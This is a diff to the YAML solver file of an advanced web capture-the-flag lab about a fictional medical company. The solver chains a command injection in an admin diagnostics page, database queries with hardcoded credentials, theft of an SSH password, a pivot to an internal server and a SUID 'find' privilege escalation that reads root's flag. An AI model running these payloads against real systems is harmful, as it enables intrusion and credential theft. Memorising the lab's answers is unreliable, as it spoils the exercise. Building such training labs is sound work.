@@ -5,11 +5,7 @@ track: Web
 difficulty: advanced
 source: platform/labs/Web/web-3-3-full-web-to-root/lab.yaml
 expected_services:
-- port: 22
-  protocol: tcp
 - port: 80
-  protocol: tcp
-- port: 3306
   protocol: tcp
 health_timeout_seconds: 60
 solver:
@@ -28,20 +24,24 @@ solver:
   - name: Dashboard displays first assessment token
     command: curl -s -b /tmp/mdc-jar http://{target.webapp}/admin-portal/dashboard 2>&1 | grep -o '1nj3ct'
     expect: 1nj3ct
-  - name: MySQL query extracts second token from audit_tokens table
-    command: mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' medcore -N -e 'SELECT value FROM audit_tokens WHERE name="assessment"' 2>&1
+  - name: Support tool executes commands on the application host
+    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; id' http://{target.webapp}/admin-portal/diagnostics 2>&1
+    expect: www-data
+  - name: Application tier reaches the database and reads token 2
+    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.audit_tokens WHERE name=\"assessment\""' http://{target.webapp}/admin-portal/diagnostics 2>&1
     expect: d4t4b4s3
-  - name: SSH credentials discoverable in database system_config table
-    command: mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' medcore -N -e 'SELECT value FROM system_config WHERE key_name="PROC_SSH_PASS"' 2>&1
+  - name: SSH credentials are readable from the database
+    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.system_config WHERE key_name=\"PROC_SSH_PASS\""' http://{target.webapp}/admin-portal/diagnostics 2>&1
     expect: Pr0c_SSH_2025#
-  - name: Pivot to internal server and read token 3
-    command: sshpass -p 'Pr0c_SSH_2025#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@{target.internal} 'cat /home/svcproc/marker.txt' 2>&1
+  - name: Pivot from the application tier to the processing server
+    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "cat /home/svcproc/marker.txt"' http://{target.webapp}/admin-portal/diagnostics 2>&1
     expect: p1v0t
-  - name: Escalate privileges via SUID find and read token 4
-    command: sshpass -p 'Pr0c_SSH_2025#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@{target.internal} 'find . -exec cat /root/flag.txt \; -quit' 2>&1
+  - name: Escalate via SUID find and read token 4
+    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "find . -exec cat /root/flag.txt \; -quit"' http://{target.webapp}/admin-portal/diagnostics 2>&1
     expect: r00t3d
-  - name: Verify complete flag
-    command: echo '{flag}'
+  - name: Assemble the assessment flag from the four live markers
+    command: t1=$(curl -s -b /tmp/mdc-jar http://{target.webapp}/admin-portal/dashboard | grep -o '1nj3ct' | head -1); t2=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.audit_tokens WHERE name=\"assessment\""' http://{target.webapp}/admin-portal/diagnostics | grep -o 'd4t4b4s3' | head -1); t3=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "cat /home/svcproc/marker.txt"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'p1v0t' | head -1); t4=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "find . -exec cat /root/flag.txt \; -quit"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'r00t3d' | head -1); printf
+      'OCR{%s_%s_%s_%s}\n' "$t1" "$t2" "$t3" "$t4"
     expect: '{flag}'
 expected_flag_count: 1
 expected_flag: '{flag}'
